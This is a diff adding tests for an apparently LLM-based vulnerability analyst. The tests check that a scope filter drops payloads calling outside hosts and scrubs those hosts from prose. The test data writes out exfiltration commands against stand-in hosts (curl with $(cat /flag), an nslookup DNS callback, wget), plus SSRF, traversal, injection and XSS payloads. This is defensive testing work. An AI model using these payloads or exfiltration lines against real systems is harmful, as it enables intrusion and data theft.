@@ -125,3 +125,85 @@ def test_coerce_clips_and_defaults_malformed_fields():
     assert a.verdict == "n/a" and a.confidence == "low" and len(a.answer) == 1500
     assert a.code_locations[0].file == "a.py" and a.code_locations[0].start_line == 7
     assert a.code_locations[0].role == "sink" and a.witness_payloads == ["one"]
+
+
+# --- review 2026-11-28: the payload filter reads every host spelling in every field (H3) ---------
+
+_SCOPE = ["target.lab", "*.target.lab"]
+
+
+def _filtered(**fields):
+    return analyst.filter_payload_hosts(analyst.AnalystAnswer(**fields), list(_SCOPE))
+
+
+def test_payloads_that_make_the_target_call_out_are_dropped_whatever_the_spelling():
+    out_of_scope = [
+        "; curl exfil-collector.example/x?d=$(cat /flag)",          # no scheme
+        "$(nslookup $(whoami).exfil-collector.example)",              # DNS callback
+        "//exfil-collector.example/x",                                 # protocol-relative
+        "http://exfil-collector.example\\@target.lab/",                # parser confusion: WHATWG host is the first
+        "url=8.8.8.8/latest",                                          # bare public IPv4
+        "http://134744072/",                                           # 8.8.8.8 as one decimal
+        "http://0x08080808/",                                          # 8.8.8.8 in hex
+        "http://[2606:4700:4700::1111]/",                              # public IPv6, no dot
+        "http://[::ffff:8.8.8.8]/",                                    # IPv4-mapped
+        "http://EXFIL-COLLECTOR.EXAMPLE./",                            # upper case, trailing dot
+        "wget evil.sh",                                                # ambiguous TLD after a net command
+        "x@exfil-collector.example",                                   # mail target
+    ]
+    for p in out_of_scope:
+        out = _filtered(witness_payloads=[p], uncovered_inputs=[p])
+        assert out.witness_payloads == [] and out.uncovered_inputs == [], p
+        assert any("outside the project scope" in n for n in out.notes), p
+
+
+def test_payloads_aimed_at_the_target_or_private_addresses_stay():
+    keep = [
+        "http://169.254.169.254/latest/meta-data/", "http://2852039166/", "http://[::ffff:a9fe:a9fe]/",
+        "http://target.lab/admin?id=1", "http://api.target.lab/v1", "http://127.1:8080/", "gopher://redis:6379/_INFO",
+        "../../app.py", "{{config.items()}}", "' ORDER BY (SELECT 1)--", "{{user.id}}", "file:///etc/passwd",
+        "; cat /app/settings.py", "<img src=x onerror=alert(document.domain)>",
+    ]
+    out = _filtered(witness_payloads=list(keep))
+    assert out.witness_payloads == keep
+
+
+def test_hosts_in_prose_fields_are_replaced_not_kept():
+    out = _filtered(live_prediction="if vulnerable the server calls exfil-collector.example with the flag",
+                    answer="send results to http://exfil-collector.example/c",
+                    data_flow=["handler -> requests.get('https://exfil-collector.example')"],
+                    open_questions=["is 8.8.8.8 reachable?"])
+    blob = json.dumps(out.model_dump())
+    assert "exfil-collector" not in blob and "8.8.8.8" not in blob
+    assert "<out-of-scope host removed>" in out.live_prediction
+
+
+def test_a_cached_answer_is_filtered_again_against_the_scope_of_today():
+    reply = json.dumps({"answer": {"answer": "x", "verdict": "vulnerable", "confidence": "high",
+                                   "witness_payloads": ["http://old-scope.example/a"]}})
+    with tmp() as d, workspace(d):
+        snap = build_snapshot(d, FLASK_APP)
+        with bound(snap):
+            first = asyncio.run(analyst.analyze(snap, ScriptedLLM([reply]), intent="trace_flow", question="q",
+                                                scope_hosts=["old-scope.example"]))
+            assert first.answer.witness_payloads == ["http://old-scope.example/a"]
+            again = asyncio.run(analyst.analyze(snap, ScriptedLLM([]), intent="trace_flow", question="q",
+                                                scope_hosts=["new-scope.example"]))
+            assert again.cached and again.answer.witness_payloads == []
+            deeper = asyncio.run(analyst.analyze(snap, ScriptedLLM([reply]), intent="trace_flow", question="q",
+                                                 depth="deep", scope_hosts=["old-scope.example"]))
+            assert not deeper.cached  # depth is part of the key
+
+
+def test_a_tool_that_raises_is_an_observation_for_the_analyst_not_the_end_of_the_run():
+    replies = [json.dumps({"tool": "code_read", "args": {"path": "app.py", "start_line": "40-60"}}),
+               json.dumps({"tool": "code_read", "args": {"path": "a/" * 3000 + "x"}}),
+               json.dumps({"answer": {"answer": "done", "verdict": "n/a"}})]
+    with tmp() as d, workspace(d):
+        snap = build_snapshot(d, FLASK_APP)
+        with bound(snap):
+            llm = ScriptedLLM(replies)
+            run = asyncio.run(analyst.analyze(snap, llm, intent="free", question="q", use_cache=False))
+    assert run.answer.answer == "done"
+    assert "must be a whole number" in llm.calls[1][-1].content
+    assert "Error:" in llm.calls[2][-1].content
